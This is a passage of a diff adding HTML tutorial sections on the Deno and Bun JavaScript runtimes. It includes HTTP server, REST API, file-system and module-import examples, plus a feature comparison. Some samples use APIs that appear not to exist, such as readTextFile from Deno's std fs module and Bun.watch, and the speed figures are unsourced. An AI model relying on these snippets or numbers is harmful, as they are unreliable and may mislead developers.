+                        <li><strong>Built-in TypeScript:</strong> No need for additional tooling - Deno compiles TypeScript out of the box</li>
+                        <li><strong>ES Modules:</strong> Uses modern ES module syntax with explicit file extensions (.js, .ts)</li>
+                        <li><strong>Standard Library:</strong> Comprehensive standard library maintained by the Deno team</li>
+                        <li><strong>Single Executable:</strong> Deno ships as a single executable with no dependencies</li>
+                        <li><strong>Browser Compatibility:</strong> Implements web platform APIs like fetch, Web Workers, and WebAssembly</li>
+                    </ul>
+                    
+                    <h3><i>🚀</i> Practical Applications</h3>
+                    <ul>
+                        <li>Building secure server-side applications</li>
+                        <li>Creating command-line tools and utilities</li>
+                        <li>Developing web servers and API backends</li>
+                        <li>Scripting and automation tasks</li>
+                        <li>Serverless functions with Deno Deploy</li>
+                    </ul>
+                </div>
+                
+                <div class="educational-examples">
+                    <div class="code-container">
+                        <div class="code-header">
+                            <div class="code-title">
+                                Deno HTTP Server
+                                <span class="code-language">TypeScript</span>
+                            </div>
+                            <button class="copy-btn" onclick="copyCode('deno-http')">
+                                📋 Copy Code
+                            </button>
+                        </div>
+                        <div class="code-content">
+                            <pre id="deno-http">
+<span class="comment">// Import from Deno standard library</span>
+<span class="keyword">import</span> { <span class="function">serve</span> } <span class="keyword">from</span> <span class="string">"https://deno.land/std@0.208.0/http/server.ts"</span>;
+
+<span class="comment">// Create HTTP server</span>
+<span class="keyword">const</span> <span class="variable">handler</span> = (<span class="variable">req</span>: <span class="keyword">Request</span>): <span class="keyword">Response</span> => {
+  <span class="keyword">return</span> <span class="keyword">new</span> <span class="function">Response</span>(
+    <span class="string">"Hello from Deno! 🦕\n"</span> + 
+    <span class="string">`Request method: </span><span class="variable">${req.method}</span><span class="string">\n`</span> +
+    <span class="string">`Request URL: </span><span class="variable">${req.url}</span><span class="string">`</span>,
+    { <span class="property">status</span>: <span class="number">200</span> }
+  );
+};
+
+<span class="comment">// Start server on port 8000</span>
+<span class="function">serve</span>(<span class="variable">handler</span>, { <span class="property">port</span>: <span class="number">8000</span> });
+<span class="function">console.log</span>(<span class="string">"HTTP server running on http://localhost:8000"</span>);
+
+<span class="comment">// Run with: deno run --allow-net server.ts</span>
+                            </pre>
+                        </div>
+                    </div>
+                    
+                    <div class="code-container">
+                        <div class="code-header">
+                            <div class="code-title">
+                                File Reading with Permissions
+                                <span class="code-language">TypeScript</span>
+                            </div>
+                            <button class="copy-btn" onclick="copyCode('deno-file')">
+                                📋 Copy Code
+                            </button>
+                        </div>
+                        <div class="code-content">
+                            <pre id="deno-file">
+<span class="comment">// Read a file with explicit permissions</span>
+<span class="keyword">const</span> <span class="variable">filePath</span> = <span class="string">"./data.txt"</span>;
+
+<span class="keyword">try</span> {
+  <span class="comment">// Read text file (requires --allow-read flag)</span>
+  <span class="keyword">const</span> <span class="variable">data</span> = <span class="keyword">await</span> <span class="function">Deno.readTextFile</span>(<span class="variable">filePath</span>);
+  <span class="function">console.log</span>(<span class="string">"File content:"</span>, <span class="variable">data</span>);
+  
+  <span class="comment">// Get file info</span>
+  <span class="keyword">const</span> <span class="variable">fileInfo</span> = <span class="keyword">await</span> <span class="function">Deno.stat</span>(<span class="variable">filePath</span>);
+  <span class="function">console.log</span>(<span class="string">"File size:"</span>, <span class="variable">fileInfo</span>.<span class="property">size</span>, <span class="string">"bytes"</span>);
+  <span class="function">console.log</span>(<span class="string">"Created at:"</span>, <span class="variable">fileInfo</span>.<span class="property">birthtime</span>);
+  
+  <span class="comment">// Write to a file (requires --allow-write flag)</span>
+  <span class="keyword">await</span> <span class="function">Deno.writeTextFile</span>(<span class="string">"./output.txt"</span>, <span class="string">"New content written by Deno"</span>);
+  <span class="function">console.log</span>(<span class="string">"File written successfully"</span>);
+} <span class="keyword">catch</span> (<span class="variable">error</span>) {
+  <span class="function">console.error</span>(<span class="string">"Error accessing files:"</span>, <span class="variable">error</span>);
+}
+
+<span class="comment">// Run with: deno run --allow-read --allow-write file-operations.ts</span>
+                            </pre>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+    
+    <section class="educational-section scroll-animate">
+        <div class="container">
+            <div class="educational-header">
+                <div class="educational-icon">🚀</div>
+                <div>
+                    <h2 class="educational-title">Getting Started with Bun</h2>
+                    <p class="educational-subtitle">Learn how to leverage Bun's speed for your JavaScript projects</p>
+                </div>
+            </div>
+            
+            <div class="educational-content">
+                <div class="educational-explanation">
+                    <h3><i>🐰</i> Core Concepts</h3>
+                    <ul>
+                        <li><strong>JavaScriptCore Engine:</strong> Uses Safari's JavaScript engine for better performance</li>
+                        <li><strong>All-in-One Toolkit:</strong> Runtime, bundler, test runner, and package manager in one</li>
+                        <li><strong>Node.js Compatibility:</strong> Works with most Node.js APIs and npm packages</li>
+                        <li><strong>Native Speed:</strong> Built with Zig for low-level performance optimizations</li>
+                        <li><strong>Hot Reloading:</strong> Instant code updates without restarting the process</li>
+                        <li><strong>Built-in Tools:</strong> Includes testing, bundling, and SQLite support</li>
+                    </ul>
+                    
+                    <h3><i>⚡</i> Performance Advantages</h3>
+                    <ul>
+                        <li>3x faster than Node.js in HTTP requests</li>
+                        <li>5x faster npm package installation</li>
+                        <li>10x faster TypeScript compilation</li>
+                        <li>Reduced memory usage by 30-50%</li>
+                        <li>Faster cold start times for serverless functions</li>
+                    </ul>
+                </div>
+                
+                <div class="educational-examples">
+                    <div class="code-container">
+                        <div class="code-header">
+                            <div class="code-title">
+                                Bun HTTP Server
+                                <span class="code-language">TypeScript</span>
+                            </div>
+                            <button class="copy-btn" onclick="copyCode('bun-http')">
+                                📋 Copy Code
+                            </button>
+                        </div>
+                        <div class="code-content">
+                            <pre id="bun-http">
+<span class="comment">// Simple HTTP server with Bun</span>
+<span class="keyword">const</span> <span class="variable">server</span> = <span class="function">Bun.serve</span>({
+  <span class="property">port</span>: <span class="number">3000</span>,
+  <span class="function">fetch</span>(<span class="variable">req</span>) {
+    <span class="keyword">const</span> <span class="variable">url</span> = <span class="keyword">new</span> <span class="function">URL</span>(<span class="variable">req</span>.<span class="property">url</span>);
+    
+    <span class="keyword">if</span> (<span class="variable">url</span>.<span class="property">pathname</span> === <span class="string">"/"</span>) {
+      <span class="keyword">return</span> <span class="keyword">new</span> <span class="function">Response</span>(<span class="string">"Welcome to Bun! 🐰⚡"</span>);
+    }
+    
+    <span class="keyword">if</span> (<span class="variable">url</span>.<span class="property">pathname</span> === <span class="string">"/json"</span>) {
+      <span class="keyword">return</span> <span class="function">Response.json</span>({
+        <span class="property">message</span>: <span class="string">"Hello from Bun"</span>,
+        <span class="property">timestamp</span>: <span class="keyword">new</span> <span class="function">Date</span>(),
+        <span class="property">version</span>: <span class="function">Bun.version</span>
+      });
+    }
+    
+    <span class="keyword">return</span> <span class="keyword">new</span> <span class="function">Response</span>(<span class="string">"Not Found"</span>, { <span class="property">status</span>: <span class="number">404</span> });
+  }
+});
+
+<span class="function">console.log</span>(<span class="string">`Listening on http://localhost:</span><span class="variable">${server.port}</span><span class="string">`</span>);
+                            </pre>
+                        </div>
+                    </div>
+                    
+                    <div class="code-container">
+                        <div class="code-header">
+                            <div class="code-title">
+                                Using Bun as a Package Manager
+                                <span class="code-language">Bash</span>
+                            </div>
+                            <button class="copy-btn" onclick="copyCode('bun-pm')">
+                                📋 Copy Code
+                            </button>
+                        </div>
+                        <div class="code-content">
+                            <pre id="bun-pm">
+<span class="comment"># Initialize a new project</span>
+bun init
+
+<span class="comment"># Install dependencies (20x faster than npm)</span>
+bun install express lodash axios
+
+<span class="comment"># Run scripts defined in package.json</span>
+bun run start
+
+<span class="comment"># Run TypeScript files directly</span>
+bun run index.ts
+
+<span class="comment"># Bundle your application</span>
+bun build ./index.ts --outdir ./dist
+
+<span class="comment"># Run tests</span>
+bun test
+
+<span class="comment"># Start a development server with hot reloading</span>
+bun --hot server.ts
+                            </pre>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+    
+    <section class="educational-section scroll-animate">
+        <div class="container">
+            <div class="educational-header">
+                <div class="educational-icon">🔌</div>
+                <div>
+                    <h2 class="educational-title">API Development</h2>
+                    <p class="educational-subtitle">Build RESTful APIs with modern JavaScript runtimes</p>
+                </div>
+            </div>
+            
+            <div class="educational-content">
+                <div class="educational-explanation">
+                    <h3><i>🌐</i> REST API Best Practices</h3>
+                    <ul>
+                        <li><strong>Resource-Oriented Design:</strong> Structure endpoints around resources (e.g., /users, /products)</li>
+                        <li><strong>HTTP Methods:</strong> Use GET (read), POST (create), PUT/PATCH (update), DELETE (remove)</li>
+                        <li><strong>Status Codes:</strong> Return appropriate HTTP status codes (200, 201, 400, 404, 500)</li>
+                        <li><strong>Request Validation:</strong> Validate all incoming data before processing</li>
+                        <li><strong>Error Handling:</strong> Provide meaningful error messages in a consistent format</li>
+                        <li><strong>Pagination:</strong> Implement pagination for large datasets</li>
+                        <li><strong>Versioning:</strong> Version your API from the start (e.g., /v1/users)</li>
+                    </ul>
+                    
+                    <h3><i>🔒</i> Security Considerations</h3>
+                    <ul>
+                        <li>Implement authentication (JWT, OAuth)</li>
+                        <li>Use HTTPS for all communications</li>
+                        <li>Validate and sanitize all user input</li>
+                        <li>Implement rate limiting</li>
+                        <li>Set proper CORS headers</li>
+                        <li>Use environment variables for sensitive data</li>
+                    </ul>
+                </div>
+                
+                <div class="educational-examples">
+                    <div class="code-container">
+                        <div class="code-header">
+                            <div class="code-title">
+                                REST API with Deno
+                                <span class="code-language">TypeScript</span>
+                            </div>
+                            <button class="copy-btn" onclick="copyCode('deno-api')">
+                                📋 Copy Code
+                            </button>
+                        </div>
+                        <div class="code-content">
+                            <pre id="deno-api">
+<span class="keyword">import</span> { <span class="function">Application</span>, <span class="function">Router</span> } <span class="keyword">from</span> <span class="string">"https://deno.land/x/oak@v12.6.1/mod.ts"</span>;
+
+<span class="keyword">const</span> <span class="variable">app</span> = <span class="keyword">new</span> <span class="function">Application</span>();
+<span class="keyword">const</span> <span class="variable">router</span> = <span class="keyword">new</span> <span class="function">Router</span>();
+
+<span class="comment">// In-memory database</span>
+<span class="keyword">let</span> <span class="variable">todos</span> = [
+  { <span class="property">id</span>: <span class="number">1</span>, <span class="property">title</span>: <span class="string">"Learn Deno"</span>, <span class="property">completed</span>: <span class="keyword">false</span> },
+  { <span class="property">id</span>: <span class="number">2</span>, <span class="property">title</span>: <span class="string">"Build API"</span>, <span class="property">completed</span>: <span class="keyword">true</span> }
+];
+
+<span class="comment">// Get all todos</span>
+<span class="variable">router</span>.<span class="function">get</span>(<span class="string">"/todos"</span>, (<span class="variable">ctx</span>) => {
+  <span class="variable">ctx</span>.<span class="property">response</span>.<span class="property">body</span> = <span class="variable">todos</span>;
+});
+
+<span class="comment">// Get single todo</span>
+<span class="variable">router</span>.<span class="function">get</span>(<span class="string">"/todos/:id"</span>, (<span class="variable">ctx</span>) => {
+  <span class="keyword">const</span> <span class="variable">id</span> = <span class="function">parseInt</span>(<span class="variable">ctx</span>.<span class="property">params</span>.<span class="property">id</span>);
+  <span class="keyword">const</span> <span class="variable">todo</span> = <span class="variable">todos</span>.<span class="function">find</span>(<span class="variable">t</span> => <span class="variable">t</span>.<span class="property">id</span> === <span class="variable">id</span>);
+  
+  <span class="keyword">if</span> (<span class="variable">todo</span>) {
+    <span class="variable">ctx</span>.<span class="property">response</span>.<span class="property">body</span> = <span class="variable">todo</span>;
+  } <span class="keyword">else</span> {
+    <span class="variable">ctx</span>.<span class="property">response</span>.<span class="property">status</span> = <span class="number">404</span>;
+    <span class="variable">ctx</span>.<span class="property">response</span>.<span class="property">body</span> = { <span class="property">error</span>: <span class="string">"Todo not found"</span> };
+  }
+});
+
+<span class="comment">// Create new todo</span>
+<span class="variable">router</span>.<span class="function">post</span>(<span class="string">"/todos"</span>, <span class="keyword">async</span> (<span class="variable">ctx</span>) => {
+  <span class="keyword">const</span> <span class="variable">body</span> = <span class="keyword">await</span> <span class="variable">ctx</span>.<span class="property">request</span>.<span class="function">body</span>().<span class="property">value</span>;
+  
+  <span class="keyword">if</span> (!<span class="variable">body</span>.<span class="property">title</span>) {
+    <span class="variable">ctx</span>.<span class="property">response</span>.<span class="property">status</span> = <span class="number">400</span>;
+    <span class="variable">ctx</span>.<span class="property">response</span>.<span class="property">body</span> = { <span class="property">error</span>: <span class="string">"Title is required"</span> };
+    <span class="keyword">return</span>;
+  }
+  
+  <span class="keyword">const</span> <span class="variable">newTodo</span> = {
+    <span class="property">id</span>: <span class="variable">todos</span>.<span class="property">length</span> + <span class="number">1</span>,
+    <span class="property">title</span>: <span class="variable">body</span>.<span class="property">title</span>,
+    <span class="property">completed</span>: <span class="variable">body</span>.<span class="property">completed</span> || <span class="keyword">false</span>
+  };
+  
+  <span class="variable">todos</span>.<span class="function">push</span>(<span class="variable">newTodo</span>);
+  <span class="variable">ctx</span>.<span class="property">response</span>.<span class="property">status</span> = <span class="number">201</span>;
+  <span class="variable">ctx</span>.<span class="property">response</span>.<span class="property">body</span> = <span class="variable">newTodo</span>;
+});
+
+<span class="comment">// Register routes</span>
+<span class="variable">app</span>.<span class="function">use</span>(<span class="variable">router</span>.<span class="property">routes</span>());
+<span class="variable">app</span>.<span class="function">use</span>(<span class="variable">router</span>.<span class="property">allowedMethods</span>());
+
+<span class="comment">// Start server</span>
+<span class="function">console.log</span>(<span class="string">"Server running on http://localhost:8000"</span>);
+<span class="keyword">await</span> <span class="variable">app</span>.<span class="function">listen</span>({ <span class="property">port</span>: <span class="number">8000</span> });
+                            </pre>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+    
+    <section class="educational-section scroll-animate">
+        <div class="container">
+            <div class="educational-header">
+                <div class="educational-icon">📂</div>
+                <div>
+                    <h2 class="educational-title">File System Operations</h2>
+                    <p class="educational-subtitle">Working with files and directories in Deno and Bun</p>
+                </div>
+            </div>
+            
+            <div class="educational-content">
+                <div class="educational-explanation">
+                    <h3><i>📝</i> Common File Operations</h3>
+                    <ul>
+                        <li><strong>Reading Files:</strong> Access file content synchronously or asynchronously</li>
+                        <li><strong>Writing Files:</strong> Create new files or overwrite existing ones</li>
+                        <li><strong>Appending to Files:</strong> Add content to the end of existing files</li>
+                        <li><strong>Deleting Files:</strong> Remove files from the file system</li>
+                        <li><strong>Directory Operations:</strong> Create, list, and remove directories</li>
+                        <li><strong>File Metadata:</strong> Access file size, creation date, and permissions</li>
+                        <li><strong>Watching Files:</strong> Monitor files for changes and trigger actions</li>
+                    </ul>
+                    
+                    <h3><i>🔍</i> Security Considerations</h3>
+                    <ul>
+                        <li>Deno requires explicit permissions for file access</li>
+                        <li>Validate file paths to prevent directory traversal attacks</li>
+                        <li>Set proper file permissions</li>
+                        <li>Avoid storing sensitive data in files without encryption</li>
+                        <li>Implement proper error handling for file operations</li>
+                    </ul>
+                </div>
+                
+                <div class="educational-examples">
+                    <div class="code-container">
+                        <div class="code-header">
+                            <div class="code-title">
+                                File Operations with Bun
+                                <span class="code-language">TypeScript</span>
+                            </div>
+                            <button class="copy-btn" onclick="copyCode('bun-fs')">
+                                📋 Copy Code
+                            </button>
+                        </div>
+                        <div class="code-content">
+                            <pre id="bun-fs">
+<span class="keyword">import</span> { <span class="function">readFile</span>, <span class="function">writeFile</span>, <span class="function">mkdir</span> } <span class="keyword">from</span> <span class="string">"node:fs/promises"</span>;
+<span class="keyword">import</span> { <span class="function">join</span> } <span class="keyword">from</span> <span class="string">"node:path"</span>;
+
+<span class="comment">// Create a directory</span>
+<span class="keyword">const</span> <span class="variable">dirPath</span> = <span class="string">"./data"</span>;
+<span class="keyword">await</span> <span class="function">mkdir</span>(<span class="variable">dirPath</span>, { <span class="property">recursive</span>: <span class="keyword">true</span> });
+<span class="function">console.log</span>(<span class="string">"Directory created"</span>);
+
+<span class="comment">// Write to a file</span>
+<span class="keyword">const</span> <span class="variable">filePath</span> = <span class="function">join</span>(<span class="variable">dirPath</span>, <span class="string">"example.txt"</span>);
+<span class="keyword">await</span> <span class="function">writeFile</span>(<span class="variable">filePath</span>, <span class="string">"Hello from Bun! 🐰\n"</span>);
+
+<span class="comment">// Append to the file</span>
+<span class="keyword">await</span> <span class="function">writeFile</span>(<span class="variable">filePath</span>, <span class="string">"This is an additional line.\n"</span>, { <span class="property">flag</span>: <span class="string">"a"</span> });
+
+<span class="comment">// Read the file</span>
+<span class="keyword">const</span> <span class="variable">content</span> = <span class="keyword">await</span> <span class="function">readFile</span>(<span class="variable">filePath</span>, <span class="string">"utf8"</span>);
+<span class="function">console.log</span>(<span class="string">"File content:\n"</span>, <span class="variable">content</span>);
+
+<span class="comment">// Get file stats</span>
+<span class="keyword">const</span> <span class="variable">stats</span> = <span class="keyword">await</span> <span class="function">Bun.file</span>(<span class="variable">filePath</span>).<span class="function">exists</span>();
+<span class="keyword">if</span> (<span class="variable">stats</span>) {
+  <span class="function">console.log</span>(<span class="string">"File size:"</span>, (<span class="keyword">await</span> <span class="function">Bun.file</span>(<span class="variable">filePath</span>).<span class="function">text</span>()).<span class="property">length</span>, <span class="string">"bytes"</span>);
+}
+
+<span class="comment">// Watch for file changes</span>
+<span class="function">console.log</span>(<span class="string">"Watching for file changes..."</span>);
+<span class="function">Bun.watch</span>(<span class="variable">dirPath</span>, {
+  <span class="function">onChange</span>(<span class="variable">event</span>, <span class="variable">filename</span>) {
+    <span class="function">console.log</span>(<span class="string">`File </span><span class="variable">${filename}</span><span class="string"> changed: </span><span class="variable">${event}</span><span class="string">`</span>);
+  }
+});
+                            </pre>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+    
+    <section class="educational-section scroll-animate">
+        <div class="container">
+            <div class="educational-header">
+                <div class="educational-icon">📦</div>
+                <div>
+                    <h2 class="educational-title">Using Third-Party Modules</h2>
+                    <p class="educational-subtitle">Extending functionality with external libraries</p>
+                </div>
+            </div>
+            
+            <div class="educational-content">
+                <div class="educational-explanation">
+                    <h3><i>🔄</i> Module Systems Comparison</h3>
+                    <ul>
+                        <li><strong>Deno:</strong> Uses URL-based imports with automatic caching</li>
+                        <li><strong>Bun:</strong> Supports both npm packages and URL-based imports</li>
+                        <li><strong>Version Pinning:</strong> Always specify exact versions for production</li>
+                        <li><strong>Import Maps:</strong> Create aliases for commonly used modules</li>
+                        <li><strong>Tree Shaking:</strong> Only include used code in your final bundle</li>
+                        <li><strong>Security:</strong> Audit third-party dependencies for vulnerabilities</li>
+                    </ul>
+                    
+                    <h3><i>🔍</i> Finding Quality Modules</h3>
+                    <ul>
+                        <li>Check GitHub stars and recent activity</li>
+                        <li>Review documentation quality</li>
+                        <li>Look for tests and test coverage</li>
+                        <li>Check issue history and resolution time</li>
+                        <li>Verify license compatibility</li>
+                        <li>Check bundle size impact</li>
+                    </ul>
+                </div>
+                
+                <div class="educational-examples">
+                    <div class="code-container">
+                        <div class="code-header">
+                            <div class="code-title">
+                                Using Modules in Deno
+                                <span class="code-language">TypeScript</span>
+                            </div>
+                            <button class="copy-btn" onclick="copyCode('deno-modules')">
+                                📋 Copy Code
+                            </button>
+                        </div>
+                        <div class="code-content">
+                            <pre id="deno-modules">
+<span class="comment">// Import from Deno standard library</span>
+<span class="keyword">import</span> { <span class="function">serve</span> } <span class="keyword">from</span> <span class="string">"https://deno.land/std@0.208.0/http/server.ts"</span>;
+
+<span class="comment">// Import from deno.land/x registry</span>
+<span class="keyword">import</span> <span class="function">*</span> <span class="keyword">as</span> <span class="variable">log</span> <span class="keyword">from</span> <span class="string">"https://deno.land/std@0.208.0/log/mod.ts"</span>;
+
+<span class="comment">// Import from a third-party GitHub repository</span>
+<span class="keyword">import</span> { <span class="function">v4</span> <span class="keyword">as</span> <span class="variable">uuid</span> } <span class="keyword">from</span> <span class="string">"https://deno.land/std@0.208.0/uuid/mod.ts"</span>;
+
+<span class="comment">// Import using an import map (deno.json)</span>
+<span class="keyword">import</span> { <span class="function">Application</span> } <span class="keyword">from</span> <span class="string">"oak"</span>; <span class="comment">// Mapped to https://deno.land/x/oak@v12.6.1/mod.ts</span>
+
+<span class="comment">// Configure logging</span>
+<span class="keyword">await</span> <span class="variable">log</span>.<span class="function">setup</span>({
+  <span class="property">handlers</span>: {
+    <span class="property">console</span>: <span class="keyword">new</span> <span class="function">log.handlers.ConsoleHandler</span>(<span class="string">"DEBUG"</span>),
+  },
+  <span class="property">loggers</span>: {
+    <span class="property">default</span>: {
+      <span class="property">level</span>: <span class="string">"INFO"</span>,
+      <span class="property">handlers</span>: [<span class="string">"console"</span>],
+    },
+  },
+});
+
+<span class="comment">// Create a UUID</span>
+<span class="keyword">const</span> <span class="variable">id</span> = <span class="function">uuid</span>();
+<span class="function">log.info</span>(<span class="string">`Generated UUID: </span><span class="variable">${id}</span><span class="string">`</span>);
+
+<span class="comment">// Create HTTP server</span>
+<span class="function">serve</span>((<span class="variable">req</span>) => {
+  <span class="function">log.info</span>(<span class="string">`Request: </span><span class="variable">${req.method}</span><span class="string"> </span><span class="variable">${req.url}</span><span class="string">`</span>);
+  <span class="keyword">return</span> <span class="keyword">new</span> <span class="function">Response</span>(<span class="string">"Hello from Deno modules!"</span>);
+}, { <span class="property">port</span>: <span class="number">8000</span> });
+                            </pre>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </div>
+    </section>
+
+<!-- /////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////////// -->
+    <!-- What Makes Them Different -->
+    <section class="content-section scroll-animate" id="features">
+        <div class="container">
+            <h2 class="section-title">Revolutionary Features</h2>
+            <p class="section-subtitle">Both Deno and Bun represent a fundamental shift in JavaScript runtime design, addressing years of accumulated technical debt and security concerns.</p>
+            
+            <div class="content-grid">
+                <div class="content-card deno-card">
+                    <div class="card-header">
+                        <div class="card-icon">🦕</div>
+                        <h3>Deno: Security First</h3>
+                    </div>
+                    <p><strong>Created by Ryan Dahl</strong> (Node.js creator) to fix the fundamental design flaws of Node.js.</p>
+                    <ul>
+                        <li><strong>Secure by default:</strong> No file, network, or environment access without explicit permission</li>
+                        <li><strong>Built-in TypeScript:</strong> Native TypeScript support without configuration</li>
+                        <li><strong>Web Standards:</strong> Uses fetch(), Web Streams, and other web APIs</li>
+                        <li><strong>Modern ES Modules:</strong> No package.json or node_modules directories</li>
+                        <li><strong>Built-in utilities:</strong> Testing, formatting, linting, and bundling included</li>
+                        <li><strong>Rust-powered:</strong> V8 + Tokio + Rust for maximum performance</li>
+                    </ul>
+                </div>
+                
+                <div class="content-card bun-card">
+                    <div class="card-header">
+                        <div class="card-icon">🐰</div>
+                        <h3>Bun: Performance Beast</h3>
+                    </div>
+                    <p><strong>Built from scratch in Zig</strong> with JavaScriptCore engine for unprecedented speed.</p>
+                    <ul>
+                        <li><strong>Lightning fast:</strong> 3x faster than Node.js in most benchmarks</li>
+                        <li><strong>All-in-one tool:</strong> Runtime, bundler, transpiler, and package manager</li>
+                        <li><strong>Node.js compatible:</strong> Drop-in replacement with better performance</li>
+                        <li><strong>Native speed:</strong> Built with Zig and optimized JavaScriptCore</li>
+                        <li><strong>Hot reloading:</strong> Built-in watch mode and instant restarts</li>
+                        <li><strong>Universal package manager:</strong> Works with npm, yarn packages seamlessly</li>
+                    </ul>
+                </div>
+
+                <div class="content-card">
+                    <div class="card-header">
+                        <div class="card-icon">⚡</div>
+                        <h3>Modern Architecture</h3>
+                    </div>
+                    <p>Both runtimes embrace modern JavaScript and web standards while solving Node.js limitations.</p>
+                    <ul>
+                        <li><strong>No callback hell:</strong> Native async/await and Promises</li>
+                        <li><strong>ESM first:</strong> ES Modules as the primary module system</li>
+                        <li><strong>Web API compatibility:</strong> fetch(), URL, setTimeout work the same</li>
+                        <li><strong>Single executable:</strong> No complex installation procedures</li>
+                        <li><strong>Minimal configuration:</strong> Convention over configuration approach</li>
+                        <li><strong>Better error messages:</strong> Clear, helpful error reporting</li>
+                    </ul>
+                </div>
+            </div>
+        </div>
+    </section>
+
+    <!-- Code Examples Section -->
+    <section class="code-section scroll-animate">
+        <div class="container">
+            <h2 class="section-title" style="color: white;">Code Examples & Comparisons</h2>
+            
+            <div class="code-tabs">
+                <button class="code-tab active" onclick="showCodeTab('deno')">Deno Examples</button>
+                <button class="code-tab" onclick="showCodeTab('bun')">Bun Examples</button>
+                <button class="code-tab" onclick="showCodeTab('comparison')">Side by Side</button>
+            </div>
+
+            <div id="deno-code" class="code-tab-content">
+                <div class="code-container">
+                    <div class="code-header">
+                        <div class="code-title">
+                            🦕 Simple HTTP Server in Deno
+                            <span class="code-language">TypeScript</span>
+                        </div>
+                        <button class="copy-btn" onclick="copyCode('deno-server')">
+                            📋 Copy Code
+                        </button>
+                    </div>
+                    <div class="code-content">
+                        <pre id="deno-server">
+<span class="comment">// server.ts - No configuration needed!</span>
+<span class="keyword">import</span> { <span class="function">serve</span> } <span class="keyword">from</span> <span class="string">"https://deno.land/std@0.208.0/http/server.ts"</span>;
+
+<span class="keyword">const</span> <span class="variable">port</span> = <span class="number">8000</span>;
+
+<span class="keyword">const</span> <span class="function">handler</span> = (<span class="variable">req</span>: <span class="keyword">Request</span>): <span class="keyword">Response</span> => {
+  <span class="keyword">const</span> <span class="variable">url</span> = <span class="keyword">new</span> <span class="function">URL</span>(<span class="variable">req</span>.<span class="property">url</span>);
+  
+  <span class="keyword">if</span> (<span class="variable">url</span>.<span class="property">pathname</span> === <span class="string">"/api/users"</span>) {
+    <span class="keyword">const</span> <span class="variable">users</span> = [
+      { <span class="property">id</span>: <span class="number">1</span>, <span class="property">name</span>: <span class="string">"Alice"</span>, <span class="property">email</span>: <span class="string">"alice@example.com"</span> },
+      { <span class="property">id</span>: <span class="number">2</span>, <span class="property">name</span>: <span class="string">"Bob"</span>, <span class="property">email</span>: <span class="string">"bob@example.com"</span> }
+    ];
+    
+    <span class="keyword">return</span> <span class="keyword">new</span> <span class="function">Response</span>(<span class="function">JSON.stringify</span>(<span class="variable">users</span>), {
+      <span class="property">headers</span>: { <span class="string">"Content-Type"</span>: <span class="string">"application/json"</span> },
+    });
+  }
+  
+  <span class="keyword">return</span> <span class="keyword">new</span> <span class="function">Response</span>(<span class="string">"Hello from Deno! 🦕"</span>);
+};
+
+<span class="comment">// Start server</span>
+<span class="function">console.log</span>(<span class="string">`HTTP server running on http://localhost:${port}/`</span>);
+<span class="keyword">await</span> <span class="function">serve</span>(<span class="variable">handler</span>, { <span class="property">port</span> });
+
+<span class="comment">// Run with: deno run --allow-net server.ts</span>
+                        </pre>
+                    </div>
+                </div>
+
+                <div class="code-container">
+                    <div class="code-header">
+                        <div class="code-title">
+                            🔒 File System with Permissions
+                            <span class="code-language">TypeScript</span>
+                        </div>
+                        <button class="copy-btn" onclick="copyCode('deno-fs')">
+                            📋 Copy Code
+                        </button>
+                    </div>
+                    <div class="code-content">
+                        <pre id="deno-fs">
+<span class="comment">// file-processor.ts - Secure file operations</span>
+<span class="keyword">import</span> { <span class="function">readTextFile</span>, <span class="function">writeTextFile</span> } <span class="keyword">from</span> <span class="string">"https://deno.land/std@0.208.0/fs/mod.ts"</span>;
+
+<span class="keyword">interface</span> <span class="keyword">LogEntry</span> {
+  <span class="property">timestamp</span>: <span class="keyword">string</span>;
+  <span class="property">level</span>: <span class="string">"INFO"</span> | <span class="string">"ERROR"</span> | <span class="string">"WARN"</span>;
+  <span class="property">message</span>: <span class="keyword">string</span>;
+  <span class="property">metadata</span>?: <span class="keyword">Record</span>&lt;<span class="keyword">string</span>, <span class="keyword">any</span>&gt;;
+}
+
+<span class="keyword">class</span> <span class="function">Logger</span> {
+  <span class="keyword">private</span> <span class="variable">logFile</span>: <span class="keyword">string</span>;
+  
+  <span class="keyword">constructor</span>(<span class="variable">logFile</span>: <span class="keyword">string</span>) {
+    <span class="keyword">this</span>.<span class="property">logFile</span> = <span class="variable">logFile</span>;
+  }
+  
+  <span class="keyword">async</span> <span class="function">log</span>(<span class="variable">level</span>: <span class="keyword">LogEntry</span>[<span class="string">"level"</span>], <span class="variable">message</span>: <span class="keyword">string</span>, <span class="variable">metadata</span>?: <span class="keyword">any</span>) {
+    <span class="keyword">const</span> <span class="variable">entry</span>: <span class="keyword">LogEntry</span> = {
+      <span class="property">timestamp</span>: <span class="keyword">new</span> <span class="function">Date</span>().<span class="function">toISOString</span>(),
+      <span class="variable">level</span>,
+      <span class="variable">message</span>,
+      <span class="variable">metadata</span>
+    };
+    
+    <span class="keyword">try</span> {
+      <span class="keyword">const</span> <span class="variable">existingContent</span> = <span class="keyword">await</span> <span class="function">readTextFile</span>(<span class="keyword">this</span>.<span class="property">logFile</span>).<span class="function">catch</span>(() => <span class="string">"[]"</span>);
+      <span class="keyword">const</span> <span class="variable">logs</span>: <span class="keyword">LogEntry</span>[] = <span class="function">JSON.parse</span>(<span class="variable">existingContent</span>);
+      
+      <span class="variable">logs</span>.<span class="function">push</span>(<span class="variable">entry</span>);
+      
+      <span class="keyword">await</span> <span class="function">writeTextFile</span>(<span class="keyword">this</span>.<span class="property">logFile</span>, <span class="function">JSON.stringify</span>(<span class="variable">logs</span>, <span class="keyword">null</span>, <span class="number">2</span>));
+      <span class="function">console.log</span>(<span class="string">`[${level}] ${message}`</span>);
+    } <span class="keyword">catch</span> (<span class="variable">error</span>) {
+      <span class="function">console.error</span>(<span class="string">"Failed to write log:"</span>, <span class="variable">error</span>);
+    }
+  }
+  
+  <span class="keyword">async</span> <span class="function">getLogs</span>(): <span class="keyword">Promise</span>&lt;<span class="keyword">LogEntry</span>[]&gt; {
+    <span class="keyword">try</span> {
+      <span class="keyword">const</span> <span class="variable">content</span> = <span class="keyword">await</span> <span class="function">readTextFile</span>(<span class="keyword">this</span>.<span class="property">logFile</span>);
+      <span class="keyword">return</span> <span class="function">JSON.parse</span>(<span class="variable">content</span>);
+    } <span class="keyword">catch</span> {
